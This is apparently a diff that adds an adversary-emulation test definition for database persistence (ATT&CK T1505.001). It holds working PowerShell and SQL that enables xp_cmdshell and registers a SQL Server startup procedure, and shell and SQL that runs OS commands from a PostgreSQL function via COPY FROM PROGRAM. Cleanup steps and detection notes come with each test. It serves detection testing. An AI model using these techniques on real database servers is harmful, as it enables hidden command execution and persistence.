@@ -1,0 +1,137 @@
+attack_technique: T1505.001
+display_name: 'Server Software Component: SQL Stored Procedures'
+tactics:
+  - persistence
+description: Adversaries abuse database server features (SQL Server stored procedures with xp_cmdshell, startup
+  procedures, PostgreSQL functions running programs) to execute commands and persist inside the database server.
+defenses:
+  - Keeping xp_cmdshell and COPY FROM PROGRAM out of reach of application accounts.
+  - Auditing configuration changes and new procedures or functions on database servers.
+tests:
+  - id: d71f43dd-ab0f-5158-925b-000e70af77c0
+    name: SQL Server startup procedure that runs OS commands through xp_cmdshell
+    description: 'On a lab SQL Server, turns on xp_cmdshell, creates a procedure in master that runs a command through
+      it, marks the procedure to run at every SQL Server start with sp_procoption, and runs it once: persistence that
+      lives inside the database server. The command is whoami; cleanup drops the procedure and turns xp_cmdshell and
+      advanced options off again.'
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      sql_server:
+        description: Lab SQL Server instance (sqlcmd -S).
+        type: string
+        default: localhost
+      proc_name:
+        description: Name of the procedure created in master.
+        type: string
+        default: sp_simtest_update
+    dependencies:
+      - check: if (Get-Command sqlcmd -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: sqlcmd is installed
+      - check: $r = (sqlcmd -S "#{sql_server}" -E -b -h -1 -W -s "," -Q "SET NOCOUNT ON; SELECT name, CAST(value_in_use
+          AS int) FROM sys.configurations WHERE name IN ('show advanced options', 'xp_cmdshell') ORDER BY name" |
+          Out-String); if ($LASTEXITCODE -eq 0 -and $r -match "show advanced options,0" -and $r -match "xp_cmdshell,0")
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The lab SQL Server is reachable with Windows authentication as a sysadmin, and xp_cmdshell and
+          advanced options are off beforehand (so cleanup restores them)
+    execute:
+      shell: powershell
+      command: |
+        $q = "EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;"
+        sqlcmd -S "#{sql_server}" -E -b -Q $q | Out-Null
+        if ($LASTEXITCODE -ne 0) { Write-Error "could not enable xp_cmdshell"; exit 1 }
+        sqlcmd -S "#{sql_server}" -E -b -d master -Q "EXEC('CREATE PROCEDURE dbo.#{proc_name} AS EXEC xp_cmdshell ''whoami''')" | Out-Null
+        if ($LASTEXITCODE -ne 0) { Write-Error "could not create the procedure"; exit 1 }
+        sqlcmd -S "#{sql_server}" -E -b -d master -Q "EXEC sp_procoption 'dbo.#{proc_name}', 'startup', 'on'" | Out-Null
+        $out = sqlcmd -S "#{sql_server}" -E -b -d master -h -1 -Q "SET NOCOUNT ON; EXEC dbo.#{proc_name}" | Out-String
+        Write-Output "procedure output (the SQL Server service account): $($out.Trim())"
+        $startup = (sqlcmd -S "#{sql_server}" -E -b -d master -h -1 -Q "SET NOCOUNT ON; SELECT OBJECTPROPERTY(OBJECT_ID('dbo.#{proc_name}'), 'ExecIsStartup')" | Out-String).Trim()
+        Write-Output "runs at SQL Server start: $startup"
+        if ($out -notmatch "\\" -or $startup -ne "1") { exit 1 }
+        exit 0
+    success_criteria: The startup procedure exists and running it returns the service account from whoami.
+    cleanup:
+      shell: powershell
+      command: |
+        sqlcmd -S "#{sql_server}" -E -d master -Q "IF OBJECT_ID('dbo.#{proc_name}') IS NOT NULL DROP PROCEDURE dbo.#{proc_name}" | Out-Null
+        sqlcmd -S "#{sql_server}" -E -Q "EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 0; RECONFIGURE; EXEC sp_configure 'show advanced options', 0; RECONFIGURE;" | Out-Null
+      verify: |
+        $r = (sqlcmd -S "#{sql_server}" -E -b -h -1 -W -s "," -Q "SET NOCOUNT ON; SELECT name, CAST(value_in_use AS int) FROM sys.configurations WHERE name IN ('show advanced options', 'xp_cmdshell') ORDER BY name; SELECT CASE WHEN OBJECT_ID('master.dbo.#{proc_name}') IS NULL THEN 'absent' ELSE 'present' END" | Out-String)
+        if ($r -match "show advanced options,0" -and $r -match "xp_cmdshell,0" -and $r -match "absent") { exit 0 } else { exit 1 }
+    analyst_notes:
+      triage: sp_configure enabling 'show advanced options' and 'xp_cmdshell', new procedures in master calling xp_cmdshell,
+        sp_procoption ... 'startup', and sqlservr.exe spawning cmd.exe; on PostgreSQL, functions using COPY ... FROM
+        PROGRAM or untrusted languages, and postgres processes spawning shells.
+      false_positives: Some DBAs use xp_cmdshell for maintenance; startup procedures and new functions that run OS
+        commands are rare.
+    references:
+      - https://attack.mitre.org/techniques/T1505/001/
+
+  - id: 01918013-e6f4-507b-8cc9-91ecbb379566
+    name: PostgreSQL function that runs OS commands with COPY FROM PROGRAM
+    description: On a lab PostgreSQL server, creates a plpgsql function that runs an operating-system command through
+      COPY ... FROM PROGRAM and calls it, the way intruders hide command execution inside a database (PostgreSQL's
+      equivalent of xp_cmdshell). The command is id; cleanup drops the function and its table.
+    source:
+      type: original
+    platforms:
+      - linux
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      pg_conn:
+        description: libpq connection string for the lab server, such as 'host=192.0.2.20 user=postgres dbname=postgres'.
+          Required.
+        type: string
+        default: ''
+    dependencies:
+      - check: command -v psql >/dev/null 2>&1 && [ -n "#{pg_conn}" ] && psql "#{pg_conn}" -At -c "SELECT rolsuper
+          FROM pg_roles WHERE rolname = current_user" | grep -q t && ! psql "#{pg_conn}" -At -c "SELECT to_regclass('simtest_out')"
+          | grep -q simtest_out
+        shell: sh
+        description: psql is installed, pg_conn reaches a lab PostgreSQL as a superuser (password through PGPASSWORD
+          or ~/.pgpass), and no simtest_out table exists
+    execute:
+      shell: sh
+      command: |
+        psql "#{pg_conn}" -v ON_ERROR_STOP=1 -q <<'SQL' || exit 1
+        CREATE TABLE simtest_out(line text);
+        CREATE FUNCTION simtest_update() RETURNS void LANGUAGE plpgsql AS $f$ BEGIN EXECUTE 'COPY simtest_out FROM PROGRAM ''id'''; END $f$;
+        SELECT simtest_update();
+        SQL
+        out=$(psql "#{pg_conn}" -At -c "SELECT line FROM simtest_out") || exit 1
+        echo "function output (the PostgreSQL server account): $out"
+        echo "$out" | grep -q "uid=" || exit 1
+    success_criteria: The function runs id on the database server and its output is in the table.
+    cleanup:
+      shell: sh
+      command: psql "#{pg_conn}" -q -c "DROP FUNCTION IF EXISTS simtest_update(); DROP TABLE IF EXISTS simtest_out;"
+        > /dev/null 2>&1
+      verify: '[ "$(psql "#{pg_conn}" -At -c "SELECT count(*) FROM pg_proc WHERE proname = ''simtest_update''")" =
+        0 ] && ! psql "#{pg_conn}" -At -c "SELECT to_regclass(''simtest_out'')" | grep -q simtest_out'
+    analyst_notes:
+      triage: sp_configure enabling 'show advanced options' and 'xp_cmdshell', new procedures in master calling xp_cmdshell,
+        sp_procoption ... 'startup', and sqlservr.exe spawning cmd.exe; on PostgreSQL, functions using COPY ... FROM
+        PROGRAM or untrusted languages, and postgres processes spawning shells.
+      false_positives: Some DBAs use xp_cmdshell for maintenance; startup procedures and new functions that run OS
+        commands are rare.
+    references:
+      - https://attack.mitre.org/techniques/T1505/001/
